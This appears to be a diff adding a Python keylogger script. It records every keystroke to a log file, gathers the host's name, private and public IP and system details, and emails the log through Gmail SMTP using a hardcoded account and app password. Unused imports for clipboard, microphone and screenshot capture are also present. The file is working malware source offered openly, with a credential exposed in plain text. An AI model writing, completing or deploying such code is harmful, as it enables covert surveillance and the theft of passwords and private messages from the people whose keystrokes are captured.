@@ -1,0 +1,132 @@
+# Libraries
+
+from email.mime.multipart import MIMEMultipart
+from email.mime.text import MIMEText
+from email.mime.base import MIMEBase
+from email import encoders
+import smtplib
+
+import socket
+import platform
+
+import win32clipboard
+
+from pynput.keyboard import Key, Listener
+
+import time
+import os
+
+from scipy.io.wavfile import write
+import sounddevice as sd
+
+from cryptography.fernet import Fernet
+
+import getpass
+from requests import get
+
+from multiprocessing import Process, freeze_support
+from PIL import ImageGrab
+
+keys_information = "log.txt"
+system_information = "systeminfo.txt"
+email_address ="completekeyloggerproject7@gmail.com"
+password = "nqee muqg ndbf dong"
+
+toaddr = "completekeyloggerproject7@gmail.com"
+
+file_name = "log.txt"
+file_path = "D:\\Keylogger\\Python\\log.txt"
+extend = "\\"
+
+def send_email(filename, attachment_path, to_address):
+    try:
+        msg = MIMEMultipart()
+        msg['From'] = email_address
+        msg['To'] = to_address
+        msg['Subject'] = "Keylogger Log File"
+
+        body = "Attached is the log file."
+        msg.attach(MIMEText(body, 'plain'))
+
+        # Open and attach the file
+        with open(attachment_path, 'rb') as attachment:
+            part = MIMEBase('application', 'octet-stream')
+            part.set_payload(attachment.read())
+            encoders.encode_base64(part)
+            part.add_header('Content-Disposition', f"attachment; filename={filename}")
+            msg.attach(part)
+
+        # Establish SMTP connection
+        server = smtplib.SMTP('smtp.gmail.com', 587)
+        server.starttls()  # Secure the connection
+        server.login(email_address, password)
+        server.sendmail(email_address, to_address, msg.as_string())
+        server.quit()
+
+        print("Email sent successfully.")
+
+    except Exception as e:
+        print(f"Error sending email: {e}")
+
+# Send the email
+send_email(file_name,file_path, toaddr)
+
+def computer_information():
+    with open(file_path + extend + system_information, "a") as f:
+        hostname = socket.gethostname()
+        IPAddr = socket.gethostbyname(hostname)
+        try:
+            public_ip = get("https://api.ipify.org").text
+            f.write("Public IP Address: " + public_ip)
+
+        except Exception:
+            f.write("Couldn't get public IP Address (most likely max query")
+
+        f.write("Processor: " + (platform.processor()) + '\n')
+        f.write("System: " + platform.system() + " " + platform.version() + '\n')
+        f.write("Machine:" + platform.machine() + "\n")
+        f.write("Hostname: " + hostname + "\n")
+        f.write("Private IP: " + IPAddr + "\n")
+
+computer_information()
+
+
+
+
+
+count = 0
+keys=()
+
+from pynput import keyboard
+import logging
+from datetime import datetime
+
+# Define log file
+log_file = "log.txt"
+
+# Configure logging to write to both file and terminal
+logging.basicConfig(
+    level=logging.DEBUG,
+    format="%(asctime)s - %(message)s",
+    handlers=[
+        logging.FileHandler(log_file),  # Write logs to file
+        logging.StreamHandler()         # Print logs to terminal
+    ]
+)
+
+def on_press(key):
+    try:
+        log_message = f"Key '{key.char}' pressed"
+    except AttributeError:
+        log_message = f"Special Key '{key}' pressed"
+
+    # Log message (writes to file and prints in terminal)
+    logging.info(log_message)
+
+def on_release(key):
+    if key == Key.esc:
+        return False
+
+# Start listening for key presses
+with keyboard.Listener(on_press=on_press) as listener:
+    listener.join()
